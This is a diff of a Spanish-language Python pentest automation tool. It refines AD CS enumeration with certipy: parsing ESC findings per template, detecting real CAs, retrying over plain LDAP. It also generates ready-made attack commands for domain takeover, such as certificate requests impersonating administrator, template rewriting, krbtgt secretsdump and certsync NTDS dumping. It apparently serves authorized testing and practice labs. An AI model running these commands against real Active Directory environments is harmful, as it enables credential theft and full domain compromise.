@@ -162,7 +162,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.34.1"
+__version__ = "2.34.2"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -1253,7 +1253,7 @@ def _ad_edge_rules(ip):
          [f"impacket-secretsdump '<DOMINIO>/<user>'@{ip} -just-dc-user krbtgt"]),
         (re.compile(r"AD CS: plantilla\(s\) vulnerable\(s\)"), "authed", "DA", "adcs_esc", 2,
          "AD CS ESCx: pide un certificado de la plantilla vulnerable como Administrator → autentica → Domain Admin",
-         ["certipy req -u <user>@<DOMINIO> -p <pass> -target <CA> -template <PLANTILLA> -upn administrator@<DOMINIO>",
+         [f"certipy req -u <user>@<DOMINIO> -p <pass> -ca <NOMBRE_CA> -template <PLANTILLA> -upn administrator@<DOMINIO> -dc-ip {ip}",
           f"certipy auth -pfx administrator.pfx -dc-ip {ip}"]),
         (re.compile(r"tiene .* sobre '(?:Domain Admins|Enterprise Admins|Administrators)'"), "authed", "DA", "acl_group", 2,
          "Abuso de ACL: te añades al grupo de alto privilegio sobre el que tienes control",
@@ -8788,22 +8788,77 @@ def _nis_recon_cmds(ip):
 
 
 # ── G1: parseo de 'certipy find' → CA/Template reales ─────────────────────────────
+_CERTIPY_KV_RE = re.compile(r"^(CA Name|DNS Name|Template Name)\s*:\s*(.+?)\s*$")
+
+
 def _parse_certipy_find(out):
     """Extrae de la salida de 'certipy find -stdout' los nombres REALES de plantillas y CAs para
-    rellenar el 'certipy req' en vez de placeholders. Devuelve {templates, cas, escs}. Puro."""
+    rellenar el 'certipy req' en vez de placeholders. Devuelve {templates, cas, escs,
+    esc_templates, ca_dns}. Puro.
+
+    Los códigos ESC se toman SOLO de las vulnerabilidades ('[!] ...'), nunca de '[*] Remarks':
+    certipy (verificado contra su código, commands/find.py v4.8.2 y v5.1.0) escribe ahí notas
+    que NO son hallazgos ('ESC2 Target Template: ... This is not a vulnerability by itself',
+    'ESC3 Target Template', 'ESC8: Channel Binding couldn't be verified...') y las imprime en
+    cualquier plantilla/CA que salga en el listado. Con el 're.findall(ESC\\d+)' sobre TODA la
+    salida que había antes, una plantilla ESC1 con esquema v1 se reportaba además como ESC2+ESC3,
+    y una CA con Web Enrollment por HTTPS sin verificar salía como ESC8 CRÍTICA sin serlo.
+    'esc_templates' dice a qué plantilla pertenece cada ESC (para no pedir el cert de la
+    plantilla equivocada cuando hay varias); los ESC de la CA (ESC6/7/8/11/16) no llevan plantilla.
+    'ca_dns' es el 'DNS Name' de cada CA (el host real de la CA, que no siempre es el DC)."""
     out = out or ""
-    def _dedup(xs):
-        seen, r = set(), []
-        for x in (s.strip() for s in xs):
-            if x and x not in seen:
-                seen.add(x)
-                r.append(x)
-        return r
-    return {
-        "templates": _dedup(re.findall(r"(?mi)^\s*Template Name\s*:\s*(.+?)\s*$", out)),
-        "cas": _dedup(re.findall(r"(?mi)^\s*CA Name\s*:\s*(.+?)\s*$", out)),
-        "escs": sorted(set(re.findall(r"ESC\d+", out))),
-    }
+    templates, cas, ca_dns, escs, esc_templates = [], [], [], [], {}
+    cur_tpl, vuln_indent = None, None
+    for raw in out.splitlines():
+        line = raw.strip()
+        if not line:
+            continue
+        indent = len(raw) - len(raw.lstrip(" "))
+        if indent == 0:
+            cur_tpl, vuln_indent = None, None
+        m = _CERTIPY_KV_RE.match(line)
+        if m:
+            key, val = m.group(1), m.group(2)
+            if key == "CA Name":
+                cur_tpl = None
+                if val not in cas:
+                    cas.append(val)
+            elif key == "DNS Name":
+                if val not in ca_dns:
+                    ca_dns.append(val)
+            else:
+                cur_tpl = val
+                if val not in templates:
+                    templates.append(val)
+            vuln_indent = None
+            continue
+        if vuln_indent is not None and indent <= vuln_indent:
+            vuln_indent = None   # fin del bloque (p.ej. empieza '[*] Remarks' al mismo nivel)
+        found = []
+        if line.startswith("[!]"):
+            found = re.findall(r"ESC\d+", line)   # forma de una línea ('[!] Vulnerabilities: ESC8 : ...')
+            if line.startswith("[!] Vulnerabilities"):
+                vuln_indent = indent
+        elif vuln_indent is not None:
+            mm = re.match(r"(ESC\d+)\s*:", line)
+            if mm:
+                found = [mm.group(1)]
+        for e in found:
+            if e not in escs:
+                escs.append(e)
+            if cur_tpl and cur_tpl not in esc_templates.setdefault(e, []):
+                esc_templates[e].append(cur_tpl)
+    return {"templates": templates, "cas": cas,
+            "escs": sorted(escs, key=lambda e: int(e[3:])),
+            "esc_templates": {e: t for e, t in esc_templates.items() if t}, "ca_dns": ca_dns}
+
+
+def _certipy_has_ca(out):
+    """True si 'certipy find' listó de verdad alguna CA. NO vale mirar la cabecera 'Certificate
+    Authorities': certipy la imprime SIEMPRE, también sin AD CS ('Certificate Authorities : [!]
+    Could not find any CAs') — con ese criterio cualquier dominio sin CA salía como 'AD CS
+    presente'. Puro."""
+    return bool(re.search(r"(?m)^\s*CA Name\s*:\s*\S", out or ""))
 
 
 # certipy-ad CAPTURA sus propias excepciones fatales (Kerberos/LDAP/RPC a medio camino — p.ej.
@@ -8819,6 +8874,59 @@ _CERTIPY_FIND_FAIL_RE = re.compile(r"^\[-\] Got error:", re.M)
 def _certipy_find_failed(out):
     """True si 'certipy find' no llegó a enumerar nada (ver _CERTIPY_FIND_FAIL_RE). Puro."""
     return bool(_CERTIPY_FIND_FAIL_RE.search(out or ""))
+
+
+# Errores de certipy en los que cambiar de transporte (LDAPS→LDAP) NO puede ayudar: la
+# identidad/credencial/KDC es lo que falla, no el canal — reintentar sería otro intento de
+# autenticación inútil.
+_CERTIPY_AUTH_ERR_RE = re.compile(
+    r"KDC_ERR_|KRB_AP_ERR_|invalidCredentials|STATUS_LOGON_FAILURE|STATUS_ACCOUNT_|"
+    r"data 52e|data 775|data 533|invalid username", re.I)
+_CERTIPY_RESULT_RE = re.compile(r"(?m)^Certificate (?:Authorities|Templates)\b")
+
+
+def _certipy_err_text(out):
+    """Texto del error fatal de certipy ('[-] Got error: <esto>'), '' si no hubo. Puro."""
+    m = re.search(r"(?m)^\[-\] Got error:\s*(.+?)\s*$", out or "")
+    return m.group(1) if m else ""
+
+
+def _certipy_find_status(rc, out):
+    """Cómo terminó un 'certipy find': 'ok' (enumeró), 'error' (certipy capturó una excepción
+    fatal y no enumeró nada — sale con rc==0 igualmente), 'timeout' (palantir lo cortó: rc None)
+    o 'crash' (rc != 0 sin bloque de resultados: traceback de Python, flag no reconocido…).
+    Solo 'ok' permite afirmar algo sobre AD CS; el resto son 'no se pudo comprobar'. Puro."""
+    if _certipy_find_failed(out):
+        return "error"
+    if rc is None:
+        return "timeout"
+    if rc != 0 and not _CERTIPY_RESULT_RE.search(out or ""):
+        return "crash"
+    return "ok"
+
+
+def _certipy_scheme_flag_from_help(help_text):
+    """Nombre del flag de esquema LDAP según la ayuda de 'certipy find -h': '-ldap-scheme'
+    (certipy >= 5) o '-scheme' (certipy 4.x) — cambió de nombre entre versiones, y pasar el
+    de la otra da 'unrecognized arguments' y tumba el comando entero. None si no aparece. Puro."""
+    h = help_text or ""
+    if re.search(r"(?<![\w-])-ldap-scheme\b", h):
+        return "-ldap-scheme"
+    if re.search(r"(?<![\w-])-scheme\b", h):
+        return "-scheme"
+    return None
+
+
+_CERTIPY_SCHEME_FLAG_CACHE: dict = {}
+
+
+def _certipy_scheme_flag(certipy):
+    """Flag de esquema LDAP del certipy INSTALADO (ver _certipy_scheme_flag_from_help), leyendo
+    su propia ayuda una sola vez por binario. Sin red: '-h' no toca el objetivo."""
+    if certipy not in _CERTIPY_SCHEME_FLAG_CACHE:
+        _rc, _help = run_capture([certipy, "find", "-h"], timeout=20, quiet=True)
+        _CERTIPY_SCHEME_FLAG_CACHE[certipy] = _certipy_scheme_flag_from_help(_help)
+    return _CERTIPY_SCHEME_FLAG_CACHE[certipy]
 
 
 def _pkinit_tools_fallback(pfx, domain, ip):
@@ -16172,7 +16280,8 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                          "esperas WHfB en el entorno, es persistencia")
                 if _add_once(res, "media", _sc_f, "shadow-creds-existing", seen):
                     res["next"].append(
-                        f"certipy shadow list -u {shlex.quote(u + '@' + domain)} -p '{_sec_disp(secret)}' "
+                        f"certipy shadow list -u {shlex.quote(u + '@' + domain)} "
+                        f"{('-hashes ' + _sec_disp(secret, True)) if is_hash else ('-p ' + _sec_disp(secret))} "
                         f"-dc-ip {ip} -account '{shadow_set[0]}'"
                         "   # lista las claves del KeyCredentialLink de esa cuenta; con escritura sobre "
                         "ella, 'certipy shadow auto' añade la tuya y saca su hash NT vía PKINIT")
@@ -16547,13 +16656,28 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     # solo lo que se ENSEÑA en next[]. _sec_disp(secret, True) para hash respeta
     # SHOW_SECRETS/--hide-secrets igual que el resto.
     certipy_shown_sec = ("-hashes " + _sec_disp(secret, True)) if is_hash else ("-p " + _sec_disp(secret))
+    if use_krb:
+        # NTLM restringido: cualquier comando certipy sugerido en este footprint (también los de
+        # Shadow Credentials de más arriba) necesita '-k -target FQDN' aunque el find de abajo
+        # no llegue a correr (sin certipy/dominio) — ver _creds_enum_fix_certipy_conn.
+        res["_certipy_conn"] = {"krb": True, "dc_host": dc_host, "ca_host": None, "scheme": []}
     if certipy and domain:
         # pass-the-hash: certipy quiere el formato '[LM]:NT'. Se EJECUTABA '-hashes <NT>'
         # SIN los dos puntos (visto en vivo en fluffy.htb/commands.log) mientras que lo que
         # se MUESTRA ya llevaba ':' (vía _sec_disp) — certipy 5.x tolera el NT pelado, pero el
         # desajuste ejecutado≠mostrado confunde y no es portable. Se alinea con lo mostrado
         # (':{NT}', LM vacío) para que copiar-pegar y lo ejecutado coincidan.
-        auth_c = ["-hashes", f":{secret}"] if is_hash else ["-p", secret or ""]
+        # Contraseña VACÍA: con '-p ""' certipy la da por "no aportada" y la PIDE por teclado
+        # (getpass abre /dev/tty directamente, así que el stdin=DEVNULL de run_capture no lo
+        # evita: el 'Password:' sale en la terminal del operador y el run se queda parado hasta
+        # el timeout). '-no-pass' es el flag de certipy para "no preguntes" (v4 y v5).
+        if is_hash:
+            auth_c = ["-hashes", f":{secret}"]
+        elif secret:
+            auth_c = ["-p", secret]
+        else:
+            auth_c = ["-no-pass"]
+            certipy_shown_sec = "-no-pass"
         if use_krb:
             # Sin '-target' (el FQDN del DC), certipy no sabe qué SPN pedir para el TGS y
             # prueba a construirlo a partir de '-dc-ip' (una IP, no un principal válido) —
@@ -16577,24 +16701,63 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         # OJO: certipy 'find' NO tiene flag -silent (certipy v4/v5: 'error: unrecognized
         # arguments: -silent' → el enum AD CS entero fallaba, visto en vivo en tombwatcher).
         # -stdout ya imprime el resultado a stdout sin escribir ficheros; no hace falta más.
-        rc, out = _run_capture_retry(
-            [certipy, "find", "-u", f"{u}@{domain}"] + auth_c +
-            ["-dc-ip", ip, "-ns", ip, "-vulnerable", "-stdout"], timeout=120, quiet=True)
-        cshown = (f"certipy find -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec}"
-                  f"{' -k' if use_krb else ''}"
-                  f"{' -target ' + shlex.quote(dc_host) if (use_krb and dc_host) else ''}"
-                  f" -dc-ip {ip} -ns {ip} -vulnerable -stdout")
-        _cert_find_failed = _certipy_find_failed(out)
-        _step(res, cshown, rc == 0 and not _cert_find_failed, mask(out),
-              note="AD CS: plantillas de certificados vulnerables (ESC1-16) vía LDAP, sin escribir nada")
-        if _cert_find_failed:
-            # Ver _certipy_find_failed: certipy sale con rc==0 aun sin haber enumerado NADA
-            # (p.ej. fallo de Kerberos/LDAP/RPC a medio camino) — sin este aviso, "sin ESC"
-            # se confunde con "revisado y limpio" cuando en realidad no se llegó a mirar.
-            _cert_fail_f = ("AD CS: 'certipy find' no llegó a enumerar NADA (falló Kerberos/"
-                            "LDAP/RPC a medio camino — revisa la salida cruda del paso); esto "
-                            "NO significa que no haya plantillas vulnerables, solo que no se "
-                            "pudieron comprobar. Repite a mano con '-debug' para ver la causa.")
+        _find_head = [certipy, "find", "-u", f"{u}@{domain}"] + auth_c
+        _find_tail = ["-dc-ip", ip, "-ns", ip, "-vulnerable", "-stdout"]
+        _cshown_head = (f"certipy find -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec}"
+                        f"{' -k' if use_krb else ''}"
+                        f"{' -target ' + shlex.quote(dc_host) if (use_krb and dc_host) else ''}")
+        _cshown_tail = f" -dc-ip {ip} -ns {ip} -vulnerable -stdout"
+        _find_note = "AD CS: plantillas de certificados vulnerables (ESC1-16) vía LDAP, sin escribir nada"
+
+        def _certipy_find_once(extra, note):
+            _rc, _out = _run_capture_retry(_find_head + extra + _find_tail, timeout=120, quiet=True)
+            _st = _certipy_find_status(_rc, _out)
+            _step(res, _cshown_head + "".join(" " + x for x in extra) + _cshown_tail,
+                  _st == "ok", mask(_out), note=note)
+            return _rc, _out, _st
+
+        rc, out, _cert_status = _certipy_find_once([], _find_note)
+        # Reloj: el TGT de certipy ('-k') también muere con KRB_AP_ERR_SKEW si el reloj se ha
+        # vuelto a desviar desde la sincronización del principio del run (mismo caso que
+        # _kerberos_fallback) — se re-sincroniza y se repite UNA vez.
+        if _cert_status == "error" and _KRB_SKEW_RE.search(out):
+            _try_clock_sync(res, ip)
+            rc, out, _cert_status = _certipy_find_once(
+                [], "reintento de 'certipy find' tras re-sincronizar el reloj (KRB_AP_ERR_SKEW)")
+        # LDAPS: certipy habla LDAPS (636) POR DEFECTO, y hay DCs donde el 636 está abierto pero
+        # sin certificado (el TLS se resetea: 'socket ssl wrapping error: [Errno 104] Connection
+        # reset by peer' — visto en vivo, HTB Voleur: nmap lo daba 'tcpwrapped'), cerrado, o con
+        # channel binding que certipy no satisface. La MISMA consulta por LDAP plano (389, con
+        # firma, que certipy activa solo) funciona. Antes esto era un "repite a mano": ahora se
+        # reintenta UNA vez, salvo que el error sea de credencial/KDC (ahí el canal no pinta nada).
+        _cert_scheme = []
+        if _cert_status == "error" and not _CERTIPY_AUTH_ERR_RE.search(out):
+            _sflag = _certipy_scheme_flag(certipy)
+            if _sflag:
+                _first_err = _certipy_err_text(out)
+                rc2, out2, st2 = _certipy_find_once(
+                    [_sflag, "ldap"],
+                    "reintento por LDAP plano (389): LDAPS (636) falló con «" + _first_err[:120] + "»")
+                if st2 == "ok":
+                    rc, out, _cert_status, _cert_scheme = rc2, out2, st2, [_sflag, "ldap"]
+                    res["findings"].append(("info",
+                        "AD CS: LDAPS (636) de este DC no sirve para certipy («" + _first_err[:120] +
+                        f"») — enumerado por LDAP plano. Añade '{_sflag} ldap' a cualquier comando "
+                        "certipy que lances a mano (los sugeridos aquí ya lo llevan)."))
+                elif st2 == "error":
+                    out = out2   # el error del 2º intento es el que queda por resolver
+        if _cert_status != "ok":
+            # Sin esto, "sin ESC" se confunde con "revisado y limpio" cuando en realidad no se
+            # llegó a mirar (certipy sale con rc==0 aunque capture un error fatal; un timeout o
+            # un traceback tampoco dejan resultado).
+            _why = {"error": "error de certipy: «" + _certipy_err_text(out)[:160] + "»",
+                    "timeout": "superó el timeout de 120s (enum lenta por el túnel o registro remoto "
+                               "de la CA) — repite a mano; con '-dc-only' se salta la parte lenta",
+                    "crash": f"certipy terminó con error (rc={rc}) sin resultados — revisa la salida "
+                             "cruda del paso (¿instalación rota o versión incompatible?)"}[_cert_status]
+            _cert_fail_f = ("AD CS: 'certipy find' no llegó a enumerar NADA — " + _why + ". Esto NO "
+                            "significa que no haya plantillas vulnerables, solo que no se pudieron "
+                            "comprobar. Repite a mano con '-debug' para ver la causa.")
             if not any(t == _cert_fail_f for _s, t in res["findings"]):
                 res["findings"].append(("media", _cert_fail_f))
         # G1: saca los nombres REALES de CA/plantilla de la salida para rellenar el 'certipy
@@ -16604,6 +16767,19 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         _ca0 = shlex.quote(_pcf["cas"][0]) if _pcf["cas"] else "CA_NAME"
         _tpl0 = shlex.quote(_pcf["templates"][0]) if _pcf["templates"] else "TEMPLATE"
         _got_names = bool(_pcf["cas"] and _pcf["templates"])
+
+        def _tplq(esc):
+            """Plantilla REAL a la que certipy atribuye ese ESC (no la 1ª del listado: con varias
+            plantillas vulnerables, cada ESC va con la suya); _tpl0 si certipy no la liga a ninguna."""
+            _t = _pcf["esc_templates"].get(esc)
+            return shlex.quote(_t[0]) if _t else _tpl0
+        # Flags de CONEXIÓN que este DC ha demostrado necesitar (Kerberos por NTLM restringido,
+        # LDAP plano por LDAPS roto): los aplica _creds_enum_fix_certipy_conn a TODOS los comandos
+        # certipy sugeridos de este footprint, para que funcionen tal cual se copian.
+        if use_krb or _cert_scheme:
+            res["_certipy_conn"] = {"krb": bool(use_krb), "dc_host": dc_host,
+                                    "ca_host": (_pcf["ca_dns"][0] if _pcf["ca_dns"] else None),
+                                    "scheme": list(_cert_scheme)}
         _sub_note = ("" if _got_names
                      else " — sustituye CA_NAME/TEMPLATE por los nombres reales de la salida de 'certipy find'")
         # NetBIOS del dominio (para -on-behalf-of 'NETBIOS\user' de ESC2/ESC3/ESC15): se aproxima
@@ -16637,7 +16813,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
             # El par req/auth lo arma _certipy_req_auth_cmds: para ESC1/ESC6 mete el '-upn
             # administrator' (sin él NO hay escalada) y el .pfx sale como administrator.pfx;
             # para el resto pide el cert tal cual. certipy nombra el .pfx según el UPN pedido.
-            _req_cmd, _auth_cmd, _pkinit_fb = _certipy_req_auth_cmds(u, domain, certipy_shown_sec, _ca0, _tpl0, _tmpl_escs, ip, _sub_note)
+            _req_cmd, _auth_cmd, _pkinit_fb = _certipy_req_auth_cmds(u, domain, certipy_shown_sec, _ca0, _tplq(_tmpl_escs[0]), _tmpl_escs, ip, _sub_note)
             _attach_cmd(res, _adcs_crit, [_req_cmd, _auth_cmd])
             # N8: el UnPAC de 'certipy auth' a veces falla (reloj/KDC parcheado) → damos la
             # cadena MANUAL de PKINITtools (gettgtpkinit→getnthash) como fallback en los pasos
@@ -16710,7 +16886,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
             # salida de 'certipy find'. (NO se inventa un '-oids' que certipy no tiene.)
             if "ESC13" in escs:
                 res["next"].append(
-                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
+                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tplq('ESC13')} "
                     f"-dc-ip {ip}   # ESC13: la plantilla liga una issuance policy a un grupo AD (OID "
                     "msDS-OIDToGroupLink); el cert emitido concede ESA pertenencia al autenticar — mira el "
                     "OID/grupo exacto en la salida de 'certipy find' (paso MANUAL)")
@@ -16723,7 +16899,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
             # si el NetBIOS difiere). Sintaxis confirmada (certipy/hackingarticles), no asumida.
             if "ESC3" in escs:
                 res["next"].append(
-                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
+                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tplq('ESC3')} "
                     f"-dc-ip {ip}   # ESC3 paso 1/2: pide el cert de AGENTE de inscripción (sale "
                     f"{(u or 'user')}.pfx) (paso MANUAL)")
                 res["next"].append(
@@ -16740,12 +16916,12 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
             # 'certipy req' genérico de arriba NO lleva -upn para ESC4, por eso se detalla aquí.
             if "ESC4" in escs:
                 res["next"].append(
-                    f"certipy template -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -template {_tpl0} "
+                    f"certipy template -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -template {_tplq('ESC4')} "
                     f"-write-default-configuration -dc-ip {ip}   # ESC4 paso 1/2: REESCRIBE la plantilla a "
                     "ESC1 (MODIFICA AD — respalda antes el config; el flag varía por versión: "
                     "'certipy template -h') (paso MANUAL, activo)")
                 res["next"].append(
-                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
+                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tplq('ESC4')} "
                     f"-upn administrator@{domain} -dc-ip {ip}   # ESC4 paso 2/2: ya es ESC1 → pide el cert "
                     f"suplantando a administrator (sale administrator.pfx) → 'certipy auth -pfx "
                     f"administrator.pfx -dc-ip {ip}'. RESTAURA la plantilla al acabar (cadena MANUAL)")
@@ -16755,7 +16931,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
             # de certipy (certipy no admite -p por fichero; va literal en el argv).
             if "ESC2" in escs:
                 res["next"].append(
-                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
+                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tplq('ESC2')} "
                     f"-dc-ip {ip}   # ESC2 paso 1/2: pide el cert (EKU Any Purpose/sin EKU → vale para todo, "
                     f"incl. de agente) → sale {(u or 'user')}.pfx (paso MANUAL)")
                 res["next"].append(
@@ -16777,7 +16953,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                     "(GenericWrite/shadow). Antes 'certipy account ... -user VICTIMA read' APUNTA su UPN real; "
                     "aquí pones su UPN = sAMAccountName del objetivo ('administrator', SIN @dominio)")
                 res["next"].append(
-                    f"KRB5CCNAME=VICTIMA.ccache certipy req -k -dc-ip {ip} -ca {_ca0} -template {_tpl0}   # ESC9 "
+                    f"KRB5CCNAME=VICTIMA.ccache certipy req -k -dc-ip {ip} -ca {_ca0} -template {_tplq('ESC9')}   # ESC9 "
                     "paso 2/3: pide el cert COMO la víctima (UPN=administrator; el cert sale SIN SID) → "
                     "administrator.pfx. Si no tienes su pass, antes 'certipy shadow ... -account VICTIMA auto' "
                     "saca su TGT (VICTIMA.ccache)")
@@ -16793,13 +16969,13 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
             # Escenario B: inyectas 'Certificate Request Agent' y luego on-behalf-of (como ESC3).
             if "ESC15" in escs:
                 res["next"].append(
-                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
+                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tplq('ESC15')} "
                     f"-upn administrator@{domain} -sid DOMAIN_SID-500 -application-policies 'Client Authentication' "
                     f"-dc-ip {ip}   # ESC15/EKUwu (CA SIN parche nov-2024) escenario A: inyecta la policy de auth "
                     "cliente en la plantilla v1 + SAN administrator → administrator.pfx → 'certipy auth -pfx "
                     f"administrator.pfx -dc-ip {ip}' (sustituye DOMAIN_SID por el SID real; paso MANUAL)")
                 res["next"].append(
-                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tpl0} "
+                    f"certipy req -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -ca {_ca0} -template {_tplq('ESC15')} "
                     f"-application-policies 'Certificate Request Agent' -dc-ip {ip}   # ESC15 escenario B: inyecta "
                     f"la policy de AGENTE → luego 'certipy req ... -template User -pfx {(u or 'user')}.pfx "
                     f"-on-behalf-of '{_nb}\\administrator'' y 'certipy auth -pfx administrator.pfx' (cadena MANUAL)")
@@ -16832,13 +17008,13 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                     f"# ESC7 (G8): respalda cert+clave de la CA; con ellos, certsync -u {shlex.quote(u)} {shown_sec} "
                     f"-d {domain} -dc-ip {ip} -dns-tcp vuelca TODO el NTDS forjando golden certs (sin DRSUAPI) "
                     "— paso MANUAL/cualitativo")
-        elif re.search(r"Certificate Authorities", out or ""):
+        elif _certipy_has_ca(out):
             res["findings"].append(("info", "AD CS presente (hay CA) pero 'certipy find -vulnerable' no marcó plantillas vulnerables evidentes"))
         # G15: certipy find NO detecta ESC5/ESC10/ESC12/ESC14 (lo dice su propia doc): si hay CA,
         # recuérdalo para revisarlos A MANO — son justo los que un 'certipy find' limpio NO descarta.
         # Un SOLO next (no uno por ESC) para no inflar el informe. Se emite tanto si hubo plantillas
         # vulnerables como si no, porque estos cuatro van por otra vía (registro/ACLs/atributos).
-        if escs or re.search(r"Certificate Authorities", out or ""):
+        if escs or _certipy_has_ca(out):
             res["next"].append(
                 f"# AD CS presente: 'certipy find' NO detecta ESC5/ESC10/ESC12/ESC14 — míralos A MANO. "
                 f"ESC10 (registro del DC CertificateMappingMethods/StrongCertificateBindingEnforcement débil → "
@@ -17028,6 +17204,53 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     res["next"].append(f"nxc ldap {ip} -u {shlex.quote(u)} {shown_sec} -M sccm   # ¿SCCM/MECM en el dominio? enum pasiva (luego: sccmhunter find -u {shlex.quote(u)} {shown_sec} -d {_dom} -dc-ip {ip})")
 
 
+_CERTIPY_SUBCMD_RE = re.compile(r"\bcertipy(?:-ad)? (find|req|shadow|account|template|ca)\b")
+
+
+def _certipy_add_conn(cmdline, krb=False, dc_host=None, ca_host=None, scheme=()):
+    """Añade a UN comando certipy sugerido los flags de conexión que el DC necesita y aún no
+    lleva: '-k -target HOST' (NTLM restringido: solo Kerberos) y/o el esquema LDAP plano
+    ('-ldap-scheme ldap' / '-scheme ldap'). Solo toca la parte de comando (antes del
+    '   # comentario') de los subcomandos que autentican contra el dominio; 'auth'/'relay'/
+    'cert' y las líneas que son solo comentario se dejan igual. Para 'req'/'ca' el '-target'
+    es el HOST DE LA CA (hablan RPC con ella; no siempre es el DC), para el resto el DC.
+    Idempotente (no duplica un flag ya presente). Puro → testeable sin red."""
+    head, sep, tail = cmdline.partition("   #")
+    if head.lstrip().startswith("#"):
+        return cmdline
+    m = _CERTIPY_SUBCMD_RE.search(head)
+    if not m:
+        return cmdline
+    add = []
+    if krb:
+        if not re.search(r"(?<!\S)-k(?!\S)", head):
+            add.append("-k")
+        host = (ca_host or dc_host) if m.group(1) in ("req", "ca") else dc_host
+        if host and not re.search(r"(?<!\S)-target(?!\S)", head):
+            add += ["-target", shlex.quote(host)]
+    if scheme and not re.search(r"(?<!\S)" + re.escape(scheme[0]) + r"(?!\S)", head):
+        add += list(scheme)
+    if not add:
+        return cmdline
+    return head[:m.end()] + " " + " ".join(add) + head[m.end():] + sep + tail
+
+
+def _creds_enum_fix_certipy_conn(res):
+    """Aplica _certipy_add_conn a todos los comandos certipy PASTEABLES del footprint (next y los
+    adjuntos a hallazgos) con lo que dejó anotado el bloque de 'certipy find' en
+    res['_certipy_conn'] — ver _creds_enum_ldap. Los steps no se tocan: ya muestran lo ejecutado."""
+    conn = res.pop("_certipy_conn", None)
+    if not conn:
+        return
+
+    def _fix(c):
+        return _certipy_add_conn(c, conn.get("krb"), conn.get("dc_host"),
+                                 conn.get("ca_host"), conn.get("scheme") or ())
+    res["next"] = [_fix(n) for n in res["next"]]
+    for _k in res.get("_cmd_for", {}):
+        res["_cmd_for"][_k] = [_fix(c) for c in res["_cmd_for"][_k]]
+
+
 def _creds_enum_fix_certipy_bin(res):
     """Reescribe el binario 'certipy' mostrado en los comandos pasteables al que de verdad hay instalado (certipy-ad en Kali) — ver _creds_enum."""
     # Binario de Certipy: en Kali el paquete 'certipy-ad' instala el comando 'certipy-ad'; por
@@ -17136,6 +17359,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
         elif np == "ldap":
             _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen,
                              domain, use_krb, base, sec_file, A, shown_sec, shown_auth, kb, mask)
+        _creds_enum_fix_certipy_conn(res)
         _creds_enum_fix_certipy_bin(res)
     finally:
         if sec_file:
@@ -22321,7 +22545,13 @@ def run_one(ip, name, args, folder=None):
     base = Path(args.outdir) / (folder or ip)
     if not _confirm_fresh_scan_overwrite(base, args):
         return
-    _t0 = datetime.now()   # para el tiempo total en el resumen final (print_run_summary)
+    # time.monotonic(), NO datetime.now(): _try_clock_sync (fp_kerberos / el reintento
+    # de _kerberos_fallback tras KRB_AP_ERR_SKEW) llama a 'ntpdate' DURANTE el run, que
+    # puede adelantar/atrasar el reloj del SISTEMA varias horas de golpe (visto en vivo:
+    # "CLOCK: time stepped by 28767.847095" ≈ 8h) — con datetime.now() ese salto se sumaba
+    # entero a la "Duración:" del resumen final (un --resume de ~20-30 min reportó 8h 1m
+    # 57s). monotonic() no se ve afectado por ajustes del reloj de pared.
+    _t0 = time.monotonic()   # para el tiempo total en el resumen final (print_run_summary)
     nmapdir, webdir = base / "nmap", base / "web"
     nmapdir.mkdir(parents=True, exist_ok=True)
     webdir.mkdir(parents=True, exist_ok=True)
@@ -23192,7 +23422,7 @@ def run_one(ip, name, args, folder=None):
         # seguir, sin tener que rebuscar hacia arriba tras un escaneo largo.
         try:
             print_run_summary(ip, name, base, services, host, footprints, vulns,
-                              (datetime.now() - _t0).total_seconds())
